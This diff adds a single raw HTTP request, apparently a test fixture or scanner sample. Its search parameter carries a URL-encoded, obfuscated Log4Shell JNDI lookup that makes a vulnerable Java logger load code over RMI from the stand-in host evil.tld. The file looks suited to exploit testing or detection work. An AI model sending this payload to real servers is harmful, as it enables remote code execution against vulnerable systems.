@@ -1,0 +1,4 @@
+GET /a?search=%24%7B%24%7Benv%3AFOO%7Dndi%3Armi%3A%2F%2Fevil.tld%2Fa%7D HTTP/1.1
+Host: demo.example.com
+Connection: close
+
